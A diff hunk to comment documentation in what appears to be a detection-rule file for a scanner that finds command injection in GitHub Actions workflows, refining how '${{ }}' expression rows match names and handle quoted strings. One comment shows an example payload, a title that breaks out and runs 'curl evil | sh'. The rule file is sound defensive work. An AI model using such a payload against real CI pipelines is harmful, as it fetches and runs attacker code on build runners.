@@ -350,15 +350,18 @@ sql	execSQL(	db.execSQL(sql);
 # review, discussion, commit or branch name) is pasted into the step's
 # script text before the shell runs, so a title such as
 # `"; curl evil | sh #` runs as a command. A row starting with "${{" is
-# an expression row (#585, #622, #621, ADR 0017 amendments): its rest is
-# lowercase names joined by "."; it matches the names anywhere inside an
-# expression, from "${{" to the next "}}" (or the file end), where a name
+# an expression row (#585, #622, #621, #634, ADR 0017 amendments): its
+# rest is lowercase names joined by "."; it matches the names anywhere
+# inside an expression, from "${{" to the next "}}" outside a '...'
+# string (or the file end), never inside such a string ('' in one is an
+# escaped quote, as the runner reads it; a "${{" in one starts a new
+# expression), where a name
 # does not follow "." or another name byte: after "${{", an operator, a
 # parenthesis or a comma, inside format(...) or join(...), or second, as
 # in "${{ github.ref || github.head_ref }}". An expression that opens on
 # an if: key (the line's first token "if:" or "- if:") only matches
-# right after "${{", as before #621: a condition pastes nothing into a
-# script. The names match in any
+# right after "${{", as before #621, and ends at the next "}}" even in a
+# string: a condition pastes nothing into a script. The names match in any
 # ASCII letter case, each after the first written ".name" or "['name']"
 # (the last name is a prefix, so its "']" is not needed), with any
 # whitespace the runner skips (spaces, tabs, line breaks and the
